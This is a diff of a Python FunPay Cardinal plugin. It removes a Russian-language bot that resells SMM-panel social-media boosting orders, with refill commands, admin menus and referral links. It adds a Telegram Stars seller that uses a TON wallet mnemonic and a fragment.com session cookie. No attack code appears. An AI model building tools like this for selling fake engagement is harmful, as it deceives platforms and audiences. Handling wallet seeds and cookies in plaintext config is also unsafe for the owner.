-                rr.raise_for_status()
-                rdata = rr.json()
-                st_ = rdata.get("status", "неизв.")
-                rm_ = rdata.get("remains", "неизв.")
-                ch_ = rdata.get("charge", "неизв.")
-                cur_ = rdata.get("currency", "неизв.")
-                c.send_message(msg_chat_id, f"Статус: {st_}")
-            except Exception as ex:
-                c.send_message(msg_chat_id, f"Ошибка при проверке")
-            return
-
-        m_refill = re.match(r'^рефилл\s+(\d+)$', msg_text.lower())
-        if m_refill:
-            order_num = m_refill.group(1)
-            c.send_message(msg_chat_id, "Запрашиваю рефилл...")
-            od_ = load_orders_data()
-            found = next((o for o in od_ if str(o["id_zakaz"]) == order_num), None)
-            if not found:
-                c.send_message(msg_chat_id, "❌ Заказ не найден в базе.")
-                return
-            cfg = load_config()
-            service_cfg = cfg["services"].get(str(found["service_number"]))
-            if not service_cfg:
-                c.send_message(msg_chat_id, f"❌ Не найден конфиг для service_number={found['service_number']}")
-                return
-            api_url = service_cfg["api_url"]
-            api_key = service_cfg["api_key"]
-            url_ = f"{api_url}?action=refill&order={order_num}&key={api_key}"
-            try:
-                rr = requests.get(url_)
-                rr.raise_for_status()
-                rdata = rr.json()
-                st_ = rdata.get("status", 0)
-                if str(st_) in ("1", "true"):
-                    c.send_message(msg_chat_id, "✅ Рефилл успешно запущен.")
-                else:
-                    c.send_message(msg_chat_id, f"❌ Рефилл отклонён (status={st_}).")
-            except Exception as ex:
-                c.send_message(msg_chat_id, f"Ошибка при запросе рефилла")
-            return
-
-        for order_id, data in waiting_for_link.items():
-            if data["buyer_id"] == msg_author_id:
-                if data["step"] == "await_link":
-                    link_m = re.search(r'(https?://\S+)', msg_text)
-                    if not link_m:
-                        c.send_message(msg_chat_id, "❌ Неверная ссылка, повторите...")
-                        return
-                    link_ = link_m.group(0)
-                    ok, reason = is_valid_link(link_)
-                    if not ok:
-                        c.send_message(msg_chat_id, reason)
-                        return
-                    data["link"] = link_
-
-                    cfg = load_config()
-                    confirm_link = cfg.get("confirm_link", True)
-
-                    if confirm_link:
-                        data["step"] = "await_confirm"
-                        c.send_message(msg_chat_id, f"✅ Ссылка принята: {link_}\nПодтвердите: + / -")
-                        return
-                    else:
-                        process_link_without_confirmation(c, data)
-                    return
-
-                elif data["step"] == "await_confirm":
-                    if msg_text.lower() == "+":
-                        process_link_without_confirmation(c, data)
-                        return
-                    elif msg_text.lower() == "-":
-                        data["step"] = "await_link"
-                        c.send_message(msg_chat_id, "❌ Подтверждение отклонено. Введите другую ссылку.")
-                        return
-                    else:
-                        c.send_message(msg_chat_id, "❌ Используйте + или -. Повторите.")
-                        return
-
-    elif isinstance(e, NewOrderEvent):
-        order_ = e.order
-        orderID = order_.id
-        orderDesc = order_.description
-        orderAmount = order_.amount
-        orderPrice = order_.price
-
-        logger.info(f"Новый заказ #{orderID}: {orderDesc}, x{orderAmount}")
-
-        cfg = load_config()
-        found_lot = get_tg_id_by_description(orderDesc, orderAmount)
-        if found_lot is None:
-            logger.info("Лот не найден по описанию. Пропуск обработки.")
-            return
-
-        service_id, real_amount, srv_number = found_lot
-
-        od_full = c.account.get_order(orderID)
-        buyer_chat_id = od_full.chat_id
-        buyer_id = od_full.buyer_id
-        buyer_username = od_full.buyer_username
-        orders_info[orderID] = {
-            "buyer_id": buyer_id,
-            "chat_id": buyer_chat_id,
-            "summa": orderPrice
-        }
-
-        save_order_info(orderID, orderPrice, orderDesc, orderPrice)
-
-        try:
-            msg_payment = cfg["messages"]["after_payment"].format(
-                buyer_username=buyer_username,
-                orderDesc=orderDesc,
-                orderPrice=orderPrice,
-                orderAmount=orderAmount
-            )
-        except KeyError as e:
-            logger.error(f"Ошибка в шаблоне сообщения: отсутствует переменная {e}")
-            msg_payment = "❤️ Спасибо за оплату! Укажите ссылку для запуска заказа."
-
-        c.send_message(buyer_chat_id, msg_payment)
-
-        waiting_for_link[str(orderID)] = {
-            "buyer_id": buyer_id,
-            "chat_id": buyer_chat_id,
-            "service_id": service_id,
-            "real_amount": real_amount,
-            "order_id_funpay": orderID,
-            "price": orderPrice,
-            "service_number": srv_number,
-            "step": "await_link"
-        }
-
-
-def start_smm(message: types.Message):
-    global RUNNING, IS_STARTED, ORDER_CHECK_THREAD, AUTO_LOTS_SEND_THREAD, cardinal_instance
-
-
-    if RUNNING:
-        bot.send_message(message.chat.id, "✅ Плагин уже запущен.")
-        return
-
-    RUNNING = True
-    IS_STARTED = True
-
-    c_ = cardinal_instance
-
-    if not ORDER_CHECK_THREAD or not ORDER_CHECK_THREAD.is_alive():
-        ORDER_CHECK_THREAD = threading.Thread(target=start_order_checking, args=(c_,))
-        ORDER_CHECK_THREAD.daemon = True
-        ORDER_CHECK_THREAD.start()
-
-    if not AUTO_LOTS_SEND_THREAD or not AUTO_LOTS_SEND_THREAD.is_alive():
-        AUTO_LOTS_SEND_THREAD = threading.Thread(target=start_auto_lots_sender, args=(c_,))
-        AUTO_LOTS_SEND_THREAD.daemon = True
-        AUTO_LOTS_SEND_THREAD.start()
-
-    bot.send_message(message.chat.id, "✅ Плагин успешно запущен.")
-
-
-def stop_smm(message: types.Message):
-    global RUNNING
-
-
-    if not RUNNING:
-        bot.send_message(message.chat.id, "❌ Плагин не запущен.")
-        return
-
-    RUNNING = False
-    bot.send_message(message.chat.id, "✅ Плагин остановлен.")
-
-
-def auto_smm_delete(message: types.Message):
-
-    if os.path.exists(ORDERS_PATH):
-        os.remove(ORDERS_PATH)
-    if os.path.exists(ORDERS_DATA_PATH):
-        os.remove(ORDERS_DATA_PATH)
-    bot.send_message(message.chat.id, "✅ Файлы заказов успешно удалены.")
-
-
-def auto_smm_settings(message: types.Message):
-
-
-    cfg = load_config()
-    lmap = cfg.get("lot_mapping", {})
-    auto_refunds = cfg.get("auto_refunds", True)
-    confirm_link = cfg.get("confirm_link", True)
-    notif_chat_id = cfg.get("notification_chat_id", "Не задан")
-    send_auto_lots = cfg.get("send_auto_lots", True)
-    send_auto_lots_interval = cfg.get("send_auto_lots_interval", 30)
-    auto_start = cfg.get("auto_start", False)
-
-    status_text = "✅ АКТИВИРОВАН"
-
-    txt_ = f"""
-🚀 <b>AUTOSMM ПАНЕЛЬ УПРАВЛЕНИЯ v{VERSION}</b> 🚀
-━━━━━━━━━━━━━━━━━━━━━━━━
-👨‍💻 <b>Разработчик:</b> {CREDITS}
-
-📊 <b>СТАТУС:</b> {status_text}
-
-💡 <b>ОСНОВНЫЕ ПАРАМЕТРЫ:</b>
- • Лотов в базе: <code>{len(lmap)}</code>
- • Автовозвраты: {'✅' if auto_refunds else '❌'}
- • Подтверждение ссылки: {'✅' if confirm_link else '❌'}
- • Отправка auto_lots.json: {'✅' if send_auto_lots else '❌'}
- • Интервал отправки: <code>{send_auto_lots_interval} мин</code>
- • Автозапуск: {'✅' if auto_start else '❌'}
-
-📞 <b>УВЕДОМЛЕНИЯ:</b> <code>{notif_chat_id}</code>
-
-📝 <b>О ПЛАГИНЕ:</b> <i>{DESCRIPTION}</i>
-━━━━━━━━━━━━━━━━━━━━━━━━
-    """.strip()
-
-    kb = InlineKeyboardMarkup(row_width=2)
-
-    kb.add(
-        InlineKeyboardButton("🛍️ Каталог лотов", callback_data="lot_settings"),
-        InlineKeyboardButton("➕ Создать новый лот", callback_data="add_new_lot")
-    )
-
-    kb.add(
-        InlineKeyboardButton("🔌 Интеграция API", callback_data="api_settings"),
-    )
-
-    kb.add(
-        InlineKeyboardButton("🌐 Доверенные сайты", callback_data="manage_websites"),
-        InlineKeyboardButton("💬 Шаблоны сообщений", callback_data="edit_messages")
-    )
-
-    kb.add(
-        InlineKeyboardButton("📊 Бэкап и аналитика", callback_data="files_menu"),
-        InlineKeyboardButton("⚙️ Тонкая настройка", callback_data="misc_settings")
-    )
-
-    kb.add(
-        InlineKeyboardButton("📚 Полезные ресурсы", callback_data="links_menu")
-    )
-
-    bot.send_message(message.chat.id, txt_, parse_mode='HTML', reply_markup=kb)
-
-
-def files_menu(call: types.CallbackQuery):
-    txt_ = """
-<b>📁 Работа с файлами</b>
-
-Здесь вы можете управлять файлами плагина, экспортировать данные и просматривать статистику.
-    """.strip()
-
-    kb_ = InlineKeyboardMarkup(row_width=2)
-
-    # Первый ряд
-    kb_.row(
-        InlineKeyboardButton("📤 Экспорт файлов", callback_data="export_files"),
-        InlineKeyboardButton("📥 Загрузить JSON", callback_data="upload_lots_json")
-    )
-
-    # Второй ряд
-    kb_.row(
-        InlineKeyboardButton("📊 Статистика 📈", callback_data="show_profit_stats"),
-        InlineKeyboardButton("📝 Логи ошибок", callback_data="export_errors")
-    )
-
-    # Третий ряд
-    kb_.row(
-        InlineKeyboardButton("🗑 Удалить заказы", callback_data="delete_orders")
-    )
-
-    # Кнопка назад
-    kb_.add(InlineKeyboardButton("🔙 Вернуться в настройки", callback_data="return_to_settings"))
-
-    bot.edit_message_text(txt_, call.message.chat.id, call.message.message_id, parse_mode='HTML', reply_markup=kb_)
-
-
-def misc_settings(call: types.CallbackQuery):
-
-    cfg = load_config()
-    auto_refunds = cfg.get("auto_refunds", True)
-    confirm_link = cfg.get("confirm_link", True)
-    send_auto_lots = cfg.get("send_auto_lots", True)
-    send_auto_lots_interval = cfg.get("send_auto_lots_interval", 30)
-    auto_start = cfg.get("auto_start", False)
-
-    txt_ = f"""
-<b>⚙️ Дополнительные настройки</b>
-
-Здесь вы можете настроить дополнительные параметры работы плагина.
-
-<b>Текущие настройки:</b>
-• Автовозвраты: <code>{'Включены ✅' if auto_refunds else 'Выключены ❌'}</code>
-• Подтверждение ссылки: <code>{'Включено ✅' if confirm_link else 'Выключено ❌'}</code>
-• Отправка файла auto_lots.json: <code>{'Включена ✅' if send_auto_lots else 'Выключена ❌'}</code>
-• Интервал отправки (минуты): <code>{send_auto_lots_interval}</code>
-• Автозапуск плагина: <code>{'Включен ✅' if auto_start else 'Выключен ❌'}</code>
-    """.strip()
-
-    kb_ = InlineKeyboardMarkup(row_width=1)
-
-    kb_.add(
-        InlineKeyboardButton(f"🔄 {'Выключить' if auto_refunds else 'Включить'} автовозвраты",
-                             callback_data="toggle_auto_refunds"),
-        InlineKeyboardButton(f"✅ {'Выключить' if confirm_link else 'Включить'} подтверждение ссылки",
-                             callback_data="toggle_confirm_link")
-    )
-
-    kb_.add(
-        InlineKeyboardButton(f"📤 {'Выключить' if send_auto_lots else 'Включить'} отправку auto_lots.json",
-                             callback_data="toggle_send_auto_lots"),
-        InlineKeyboardButton("⏱️ Изменить интервал отправки", callback_data="change_send_interval")
-    )
-
-    kb_.add(
-        InlineKeyboardButton(f"🚀 {'Выключить' if auto_start else 'Включить'} автозапуск плагина",
-                             callback_data="toggle_auto_start"),
-        InlineKeyboardButton("🔄 Обновить номера лотов", callback_data="update_lot_ids")
-    )
-
-    kb_.add(
-        InlineKeyboardButton("🗑 Удалить все лоты", callback_data="delete_all_lots"),
-        InlineKeyboardButton("📩 Указать Chat ID для уведомлений", callback_data="set_notification_chat_id")
-    )
-
-    kb_.add(
-        InlineKeyboardButton("🔙 Вернуться в настройки", callback_data="return_to_settings")
-    )
-
-    bot.edit_message_text(txt_, call.message.chat.id, call.message.message_id, parse_mode='HTML', reply_markup=kb_)
-
-
-def links_menu(call: types.CallbackQuery):
-
-
-    txt_ = """
-<b>🔗 Полезные ссылки</b>
-
-Здесь вы найдете важные ссылки для работы с плагином и сервисами SMM.
-    """.strip()
-
-    kb_ = InlineKeyboardMarkup(row_width=2)
-
-    kb_.row(
-        InlineKeyboardButton("👨‍💻 Крутой парень", url="https://t.me/hhruwin"),
-        InlineKeyboardButton("💬 Поддержка", url="https://t.me/hhruwin")
-    )
-
-    kb_.row(
-        InlineKeyboardButton("🌐 Twiboost", url="https://twiboost.com/ref3425032"), 
-        InlineKeyboardButton("🌐 Vexboost", url="https://vexboost.ru/ref2749432"),
-        InlineKeyboardButton("🌐 SonarSmm", url="https://sonarsmm.store/ref3429606"),
-        InlineKeyboardButton("🌐 Looksmm", url="https://looksmm.ru/ref2750518")
-    )
-
-    kb_.add(InlineKeyboardButton("🔙 Вернуться в настройки", callback_data="return_to_settings"))
-
-    bot.edit_message_text(txt_, call.message.chat.id, call.message.message_id, parse_mode='HTML', reply_markup=kb_)
-
-
-def get_statistics():
-    """Возвращает полную статистику (совместимую с существующим кодом)"""
-    if not os.path.exists(ORDERS_PATH):
+        for frag_key in default_config["fragment_api"]:
+            if frag_key not in config["fragment_api"]:
+                config["fragment_api"][frag_key] = default_config["fragment_api"][frag_key]
+    if "user_id" not in config:
+        config["user_id"] = default_config["user_id"]
+    if "completed_order_message" not in config:
+        config["completed_order_message"] = default_config["completed_order_message"]
+    if "AUTO_REFUND" not in config:
+        config["AUTO_REFUND"] = default_config["AUTO_REFUND"]
+    if "SEND_SUCCESS_NOTIFICATION" not in config:
+        config["SEND_SUCCESS_NOTIFICATION"] = default_config["SEND_SUCCESS_NOTIFICATION"]
+    if "ADDRESS" not in config:
+        config["ADDRESS"] = default_config["ADDRESS"]
+    if "TON_RATE_API" not in config:
+        config["TON_RATE_API"] = default_config["TON_RATE_API"]
+    with open(CONFIG_FILE, "w", encoding="utf-8") as f:
+        json.dump(config, f, indent=4, ensure_ascii=False)
+    return config
+
+
+config = load_config()
+
+API_KEY = config["API_KEY"]
+IS_TESTNET = config["IS_TESTNET"]
+MNEMONIC: list[str] = config["MNEMONIC"]
+ADDRESS = config["ADDRESS"]
+DESTINATION_ADDRESS = config["DESTINATION_ADDRESS"]
+ALLOWED_QUANTITIES = config["ALLOWED_QUANTITIES"]
+USER_ID = config["user_id"]
+COMPLETED_ORDER_MESSAGE = config["completed_order_message"]
+TON_RATE_API = config["TON_RATE_API"]
+
+logger = logging.getLogger("FPC.autostars")
+logger.setLevel(logging.DEBUG)
+
+FRAGMENT_HASH = config["fragment_api"]["hash"]
+FRAGMENT_COOKIE = config["fragment_api"]["cookie"]
+FRAGMENT_URL = config["fragment_api"]["url"]
+SUBCATEGORY_ID = config["fragment_api"].get("subcategory_id", 2418)
+
+url = f"{FRAGMENT_URL}?hash={FRAGMENT_HASH}"
+headers = {
+    "Accept": "application/json, text/javascript, */*; q=0.01",
+    "Accept-Encoding": "gzip, deflate, br, zstd",
+    "Accept-Language": "ru",
+    "Connection": "keep-alive",
+    "Content-Type": "application/x-www-form-urlencoded; charset=UTF-8",
+    "Cookie": FRAGMENT_COOKIE,
+    "Host": "fragment.com",
+    "Origin": "https://fragment.com",
+    "Referer": "https://fragment.com/stars/buy",
+    "Sec-Fetch-Dest": "empty",
+    "Sec-Fetch-Mode": "cors",
+    "Sec-Fetch-Site": "same-origin",
+    "User-Agent": "Mozilla/5.0 (Windows NT 6.1; Win64; x64; rv:131.0) Gecko/20010101 Firefox/131.0",
+    "X-Requested-With": "XMLHttpRequest",
+}
+
+
+def decoder(data: str) -> bytes:
+    while len(data) % 4 != 0:
+        data += "="
+    return base64.b64decode(data)
+
+
+def decoder2(data: bytes) -> str:
+    decoded_data = data.decode("latin1")
+    ref_id = decoded_data.split("Ref#")[-1]
+    return ref_id
+
+
+def remove_at_symbol(username: str) -> str:
+    if username.startswith("@"):
+        return username[1:]
+    return username
+
+
+def generate_order_graph(date_str: str) -> io.BytesIO:
+    if date_str not in stats_data:
         return None
 
-    with open(ORDERS_PATH, 'r', encoding='utf-8') as f:
-        orders = json.load(f)
+    day_stats = stats_data[date_str]
+    successful = day_stats.get("successful_transactions", 0)
+    unsuccessful = day_stats.get("unsuccessful_transactions", 0)
+    quantities = day_stats.get("quantities_sold", {})
 
-    now = datetime.now()
-    day_ago = now - timedelta(days=1)
-    week_ago = now - timedelta(days=7)
-    month_ago = now - timedelta(days=30)
+    categories = list(quantities.keys())
+    quantities_sold = list(quantities.values())
 
-    def filter_orders(period):
-        return [o for o in orders if datetime.strptime(o["date"], "%Y-%m-%d %H:%M:%S") >= period]
+    fig, ax = plt.subplots(figsize=(8, 6))
 
-    day_orders = filter_orders(day_ago)
-    week_orders = filter_orders(week_ago)
-    month_orders = filter_orders(month_ago)
-
-    def calculate_profit(orders_list):
-        total = sum(o["summa"] for o in orders_list)
-        chistota = sum(o.get("chistota", o["summa"] - o.get("spent", 0)) for o in orders_list)
-        return len(orders_list), total, round(chistota, 2)
-
-    day_orders_count, day_total, day_chistota = calculate_profit(day_orders)
-    week_orders_count, week_total, week_chistota = calculate_profit(week_orders)
-    month_orders_count, month_total, month_chistota = calculate_profit(month_orders)
-    all_orders_count, all_total, all_chistota = calculate_profit(orders)
-
-    return {
-        "day_orders": day_orders_count,
-        "day_total": day_total,
-        "day_chistota": day_chistota,
-        "week_orders": week_orders_count,
-        "week_total": week_total,
-        "week_chistota": week_chistota,
-        "month_orders": month_orders_count,
-        "month_total": month_total,
-        "month_chistota": month_chistota,
-        "all_time_orders": all_orders_count,
-        "all_time_total": all_total,
-        "all_time_chistota": all_chistota,
-    }
-
-
-def generate_lots_keyboard(page: int = 0) -> InlineKeyboardMarkup:
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    items = list(lot_map.items())
-
-    per_page = 10
-    start_ = page * per_page
-    end_ = start_ + per_page
-    chunk = items[start_:end_]
-
-    kb_ = InlineKeyboardMarkup(row_width=1)
-    for lot_key, lot_data in chunk:
-        name_ = lot_data["name"]
-        sid_ = lot_data["service_id"]
-        qty_ = lot_data["quantity"]
-        snum_ = lot_data.get("service_number", 1)
-        btn_text = f"{name_} [ID={sid_}, Q={qty_}, S={snum_}]"
-        cd_ = f"edit_lot_{lot_key}"
-        kb_.add(InlineKeyboardButton(btn_text, callback_data=cd_))
-
-    nav_buttons = []
-    if page > 0:
-        nav_buttons.append(InlineKeyboardButton("⬅️", callback_data=f"prev_page_{page - 1}"))
-    if end_ < len(items):
-        nav_buttons.append(InlineKeyboardButton("➡️", callback_data=f"next_page_{page + 1}"))
-    if nav_buttons:
-        kb_.row(*nav_buttons)
-
-    kb_.add(InlineKeyboardButton("🔙 Назад", callback_data="return_to_settings"))
-    return kb_
-
-
-def edit_lot(call: types.CallbackQuery, lot_key: str):
-
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    if lot_key not in lot_map:
-        bot.edit_message_text(f"❌ Лот {lot_key} не найден.", call.message.chat.id, call.message.message_id)
-        return
-
-    ld_ = lot_map[lot_key]
-    txt_ = f"""
-<b>{lot_key}</b>
-Название: <code>{ld_['name']}</code>
-ID услуги: <code>{ld_['service_id']}</code>
-Кол-во: <code>{ld_['quantity']}</code>
-S#: <code>{ld_.get('service_number', 1)}</code>
-""".strip()
-
-    kb_ = InlineKeyboardMarkup(row_width=1)
-    kb_.add(
-        InlineKeyboardButton("Изменить название", callback_data=f"change_name_{lot_key}"),
-        InlineKeyboardButton("Изменить ID услуги", callback_data=f"change_id_{lot_key}"),
-        InlineKeyboardButton("Изменить количество", callback_data=f"change_quantity_{lot_key}"),
-        InlineKeyboardButton("Изменить сервис#", callback_data=f"change_snum_{lot_key}"),
+    ax.bar(
+        ["Успешные", "Неуспешные"],
+        [successful, unsuccessful],
+        color=["green", "red"],
+        label="Статус заказов",
     )
-    kb_.add(InlineKeyboardButton("❌ Удалить лот", callback_data=f"delete_one_lot_{lot_key}"))
-    kb_.add(InlineKeyboardButton("◀️ К списку", callback_data="return_to_lots"))
-    bot.edit_message_text(txt_, call.message.chat.id, call.message.message_id, parse_mode="HTML", reply_markup=kb_)
+
+    ax2 = ax.twinx()
+    ax2.bar(
+        categories, quantities_sold, color="blue", alpha=0.5, label="Количество Stars"
+    )
+
+    ax.set_xlabel("Типы заказов")
+    ax.set_ylabel("Количество заказов")
+    ax2.set_ylabel("Количество проданных Stars")
+
+    plt.title(f"Статистика заказов и проданных Stars за {date_str}")
+    fig.tight_layout()
+
+    image_stream = io.BytesIO()
+    plt.savefig(image_stream, format="png")
+    image_stream.seek(0)
+    plt.close(fig)
+
+    return image_stream
 
 
-def delete_one_lot(call: types.CallbackQuery, lot_key: str):
-
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    if lot_key in lot_map:
-        del lot_map[lot_key]
-        cfg["lot_mapping"] = lot_map
-        reindex_lots(cfg)
-        bot.edit_message_text(f"✅ Лот {lot_key} удалён и лоты переиндексированы.", call.message.chat.id,
-                              call.message.message_id, reply_markup=generate_lots_keyboard(0))
-    else:
-        bot.edit_message_text(f"❌ Лот {lot_key} не найден.", call.message.chat.id, call.message.message_id)
-
-
-def delete_all_lots_func(call: types.CallbackQuery):
-
-    cfg = load_config()
-    preserved_notification_chat_id = cfg.get("notification_chat_id")
-    preserved_services = cfg.get("services", {})
-
-    new_config = {
-        "lot_mapping": {},
-        "services": preserved_services,
-        "auto_refunds": cfg.get("auto_refunds", True),
-        "messages": cfg.get("messages", {}),
-        "notification_chat_id": preserved_notification_chat_id
-    }
-
-    save_config(new_config)
-    bot.edit_message_text("✅ Все лоты успешно удалены. Chat ID и сервисы сохранены.",
-                          call.message.chat.id,
-                          call.message.message_id)
-
-
-def process_name_change(message: types.Message, lot_key: str):
-
-    new_name = message.text.strip()
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    if lot_key not in lot_map:
-        bot.send_message(message.chat.id, f"❌ Лот {lot_key} не найден.")
-        return
-    lot_map[lot_key]["name"] = new_name
-    cfg["lot_mapping"] = lot_map
-    save_config(cfg)
-    kb_ = InlineKeyboardMarkup()
-    kb_.add(InlineKeyboardButton("◀️ К лотам", callback_data="return_to_lots"))
-    bot.send_message(message.chat.id, f"✅ Название лота {lot_key} изменено на {new_name}.", reply_markup=kb_)
-
-
-def process_id_change(message: types.Message, lot_key: str):
-
+def get_ton_rate() -> float:
     try:
-        new_id = int(message.text.strip())
-    except ValueError:
-        bot.send_message(message.chat.id, "❌ Ошибка: ID услуги должно быть числом.")
-        return
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    if lot_key not in lot_map:
-        bot.send_message(message.chat.id, f"❌ Лот {lot_key} не найден.")
-        return
-    lot_map[lot_key]["service_id"] = new_id
-    cfg["lot_mapping"] = lot_map
-    save_config(cfg)
-    kb_ = InlineKeyboardMarkup()
-    kb_.add(InlineKeyboardButton("◀️ К лотам", callback_data="return_to_lots"))
-    bot.send_message(message.chat.id, f"✅ ID услуги для {lot_key} изменён на {new_id}.", reply_markup=kb_)
-
-
-def process_quantity_change(message: types.Message, lot_key: str):
-
-    try:
-        new_q = int(message.text.strip())
-    except ValueError:
-        bot.send_message(message.chat.id, "❌ Ошибка: Количество должно быть числом.")
-        return
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-    if lot_key not in lot_map:
-        bot.send_message(message.chat.id, f"❌ Лот {lot_key} не найден.")
-        return
-    lot_map[lot_key]["quantity"] = new_q
-    cfg["lot_mapping"] = lot_map
-    save_config(cfg)
-    kb_ = InlineKeyboardMarkup()
-    kb_.add(InlineKeyboardButton("◀️ К лотам", callback_data="return_to_lots"))
-    bot.send_message(message.chat.id, f"✅ Количество для {lot_key} изменено на {new_q}.", reply_markup=kb_)
-
-
-def process_service_num_change(message: types.Message, lot_key: str):
-
-    try:
-        new_snum = int(message.text.strip())
-        cfg = load_config()
-        if str(new_snum) not in cfg["services"]:
-            bot.send_message(message.chat.id, f"❌ Ошибка: Сервис #{new_snum} не существует.")
-            return
-        lot_map = cfg.get("lot_mapping", {})
-        if lot_key not in lot_map:
-            bot.send_message(message.chat.id, f"❌ Лот {lot_key} не найден.")
-            return
-        lot_map[lot_key]["service_number"] = new_snum
-        cfg["lot_mapping"] = lot_map
-        save_config(cfg)
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("◀️ К лотам", callback_data="return_to_lots"))
-        bot.send_message(message.chat.id, f"✅ Номер сервиса для {lot_key} изменён на {new_snum}.", reply_markup=kb_)
-    except ValueError:
-        bot.send_message(message.chat.id, "❌ Ошибка: Введите номер сервиса (число).")
-
-
-def process_new_lot_id_step(message: types.Message):
-
-    try:
-        lot_id = int(message.text.strip())
-    except ValueError:
-        bot.send_message(message.chat.id, "❌ Ошибка: ID лота должно быть числом.")
-        return
-
-    try:
-        lot_fields = cardinal_instance.account.get_lot_fields(lot_id)
-        fields = lot_fields.fields
-        name = fields.get("fields[summary][ru]", "Без названия")
+        response = requests.get(TON_RATE_API)
+        response.raise_for_status()
+        data = response.json()
+        return data["the-open-network"]["rub"]
     except Exception as e:
-        bot.send_message(message.chat.id, f"❌ Не удалось получить данные лота: {e}")
-        return
-
-    cfg = load_config()
-    lot_map = cfg.get("lot_mapping", {})
-
-    new_lot_key = f"lot_{len(lot_map) + 1}"
-
-    lot_map[new_lot_key] = {
-        "name": name,
-        "service_id": 1,
-        "quantity": 1,
-        "service_number": 1
-    }
-
-    cfg["lot_mapping"] = lot_map
-    save_config(cfg)
-
-    kb_ = InlineKeyboardMarkup()
-    kb_.add(InlineKeyboardButton("🔙 К настройкам", callback_data="return_to_settings"))
-    bot.send_message(message.chat.id, f"✅ Добавлен новый лот {new_lot_key} с названием: {name}", reply_markup=kb_)
+        logger.error(f"Ошибка при получении курса TON: {e}")
+        return None
 
 
-def api_settings_menu(call):
+STATS_FILE = "plugins/stars_stats.json"
 
-    cfg = load_config()
-    services = cfg["services"]
 
-    text_ = """
-<b>⚙️ Настройки API сервисов SMM</b>
+def load_stats() -> dict:
+    os.makedirs(os.path.dirname(STATS_FILE), exist_ok=True)
+    if not os.path.exists(STATS_FILE):
+        with open(STATS_FILE, "w", encoding="utf-8") as f:
+            json.dump({}, f, ensure_ascii=False)
+    with open(STATS_FILE, "r", encoding="utf-8") as f:
+        stats = json.load(f)
+    
+    for date_data in stats.values():
+        if "total_profit" not in date_data:
+            date_data["total_profit"] = 0.0
+        if "total_revenue" not in date_data:
+            date_data["total_revenue"] = 0.0
+        if "total_cost" not in date_data:
+            date_data["total_cost"] = 0.0
+        for tx in date_data.get("transactions", []):
+            if "profit" not in tx:
+                tx["profit"] = 0.0
+            if "revenue" not in tx:
+                tx["revenue"] = 0.0
+            if "cost" not in tx:
+                tx["cost"] = 0.0
+    return stats
 
-Здесь вы можете настроить подключение к различным SMM-сервисам, 
-проверить баланс или добавить новые сервисы.
-"""
 
-    for srv_num, srv_data in services.items():
-        text_ += f"""
-<b>📡 Сервис #{srv_num}</b>
-• <b>URL:</b> <code>{srv_data['api_url']}</code>
-• <b>API KEY:</b> <code>{srv_data['api_key']}</code>
-"""
+def save_stats(stats_data: dict):
+    with open(STATS_FILE, "w", encoding="utf-8") as f:
+        json.dump(stats_data, f, indent=4, ensure_ascii=False)
 
-    kb = InlineKeyboardMarkup(row_width=2)
 
-    kb.row(InlineKeyboardButton("📡 API URLs", callback_data="header_no_action"))
+stats_data = load_stats()
 
-    api_buttons = []
-    for srv_num in services:
-        api_buttons.append(InlineKeyboardButton(f"Сервис #{srv_num}", callback_data=f"edit_apiurl_{srv_num}"))
-    kb.add(*api_buttons)
 
-    kb.row(InlineKeyboardButton("🔑 API Keys", callback_data="header_no_action"))
-
-    key_buttons = []
-    for srv_num in services:
-        key_buttons.append(InlineKeyboardButton(f"Ключ #{srv_num}", callback_data=f"edit_apikey_{srv_num}"))
-    kb.add(*key_buttons)
-
-    kb.row(InlineKeyboardButton("💰 Балансы сервисов", callback_data="header_no_action"))
-
-    balance_buttons = []
-    for srv_num in services:
-        balance_buttons.append(InlineKeyboardButton(f"Баланс #{srv_num}", callback_data=f"check_balance_{srv_num}"))
-    kb.add(*balance_buttons)
-
-    kb.row(
-        InlineKeyboardButton("➕ Добавить сервис", callback_data="add_service"),
-        InlineKeyboardButton("🗑 Удалить сервис", callback_data="delete_service")
+def send_error_with_inline_url(c, USER_ID, orderID: str, error: str):
+    keyboard = InlineKeyboardMarkup(row_width=1)
+    keyboard.add(
+        InlineKeyboardButton(
+            text="Открыть заказ FunPay", url=f"https://funpay.com/orders/{orderID}/"
+        )
+    )
+    keyboard.add(
+        InlineKeyboardButton(
+            text="Вернуть заказ", callback_data=f"refund_order_{orderID}"
+        )
     )
 
-    kb.add(InlineKeyboardButton("🔙 Вернуться в настройки", callback_data="return_to_settings"))
-
-    bot.edit_message_text(text_, call.message.chat.id, call.message.message_id, parse_mode="HTML", reply_markup=kb)
-
-
-def process_apiurl_change(message: types.Message, service_idx: int):
-
-
-    new_url = message.text.strip()
-
-    if not new_url.startswith(("http://", "https://")):
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, "❌ URL должен начинаться с http:// или https://", reply_markup=kb_)
-        return
-
-    cfg = load_config()
-    if str(service_idx) not in cfg["services"]:
-        kb_ = InlineKeyboardMarkup()
-        kb_.add(InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings"))
-        bot.send_message(message.chat.id, f"❌ Сервис #{service_idx} не найден в конфигурации.", reply_markup=kb_)
-        return
-
-    old_url = cfg["services"][str(service_idx)]["api_url"]
-    cfg["services"][str(service_idx)]["api_url"] = new_url
-    save_config(cfg)
-
-    kb_ = InlineKeyboardMarkup(row_width=1)
-    kb_.add(
-        InlineKeyboardButton("✅ Проверить баланс", callback_data=f"check_balance_{service_idx}"),
-        InlineKeyboardButton("🔙 К настройкам API", callback_data="api_settings")
+    text_message = (
+        f"🔴 У вас произошла ошибка в заказе #{orderID}\n"
+        f"Ошибка: {error}\n"
+        "Просьба вернуть средства"
     )
 
-    text_ = f"""
-✅ <b>URL сервиса #{service_idx} успешно обновлен!</b>
-
-• <b>Было:</b> <code>{old_url}</code>
-• <b>Стало:</b> <code>{new_url}</code>
-
-Вы можете сразу проверить баланс сервиса для проверки работоспособности.
-    """.strip()
-
-    bot.send_message(message.chat.id, text_, parse_mode="HTML", reply_markup=kb_)
-
-
